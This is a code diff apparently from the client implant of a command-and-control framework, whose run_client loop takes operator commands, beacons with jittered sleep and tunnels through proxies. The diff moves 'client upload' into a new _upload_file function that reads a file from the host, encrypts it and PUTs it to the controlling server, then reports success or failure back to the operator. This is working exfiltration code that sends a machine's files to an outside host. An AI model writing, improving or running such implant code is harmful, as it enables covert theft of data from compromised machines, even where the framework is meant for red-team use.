@@ -353,21 +353,10 @@ def run_client(
             filepath = get_filename(command)
             if filepath is None:
                 continue
-            filename = path.basename(filepath)
-            encrypted_fn = cipher.encrypt(filename.encode()).decode()
-            upload_uri = get_uri("file_upload")
-            try:
-                with open(filepath, "rb") as f:
-                    encrypted_file = cipher.encrypt(f.read())
-                    session.put(
-                        f"{base_url}{upload_uri}/{encrypted_fn}",
-                        data=encrypted_file,
-                        stream=True,
-                        proxies=proxy if proxy else None,
-                        headers=build_headers("file_upload"),
-                    )
-            except (FileNotFoundError, PermissionError, OSError):
-                post_output(f"Unable to access {filepath}.\n")
+            _upload_file(
+                session, base_url, filepath, cipher,
+                get_uri, build_headers, proxy, post_output,
+            )
 
         elif command.startswith("client zip"):
             filepath = get_filename(command)
@@ -525,6 +514,44 @@ def run_client(
             # HTTP's poll pacing. The socket blocks for command_timeout instead,
             # so this would only add dead time to a persistent connection.
             jittered_sleep(beacon.sleep_seconds, beacon.jitter_percent)
+
+
+def _upload_file(session, base_url, filepath, cipher, get_uri, build_headers, proxy, post_output) -> None:
+    """Upload one file and report every outcome through `post_output`.
+
+    `client upload` was the only transfer that stayed silent on success, so the
+    activity log's FIFO pairing attached the *next* command's output to the
+    upload row. Success, a refused PUT (413/400) and an undeliverable one now
+    all produce exactly one result POST.
+    """
+    filename = path.basename(filepath)
+    try:
+        with open(filepath, "rb") as f:
+            encrypted_file = cipher.encrypt(f.read())
+    except (FileNotFoundError, PermissionError, OSError):
+        post_output(f"Unable to access {filepath}.\n")
+        return
+
+    encrypted_fn = cipher.encrypt(filename.encode()).decode()
+    upload_uri = get_uri("file_upload")
+    try:
+        resp = session.put(
+            f"{base_url}{upload_uri}/{encrypted_fn}",
+            data=encrypted_file,
+            stream=True,
+            proxies=proxy if proxy else None,
+            headers=build_headers("file_upload"),
+        )
+    except RequestException:
+        post_output(f"Upload of {filename} could not be delivered to the server.\n")
+        return
+
+    if _status_is_success(resp.status_code):
+        post_output(f"{filename} has been written to the server.\n")
+    else:
+        post_output(
+            f"Upload of {filename} was refused by the server (HTTP {resp.status_code}).\n"
+        )
 
 
 def _handle_socks_proxy(command, post_output):
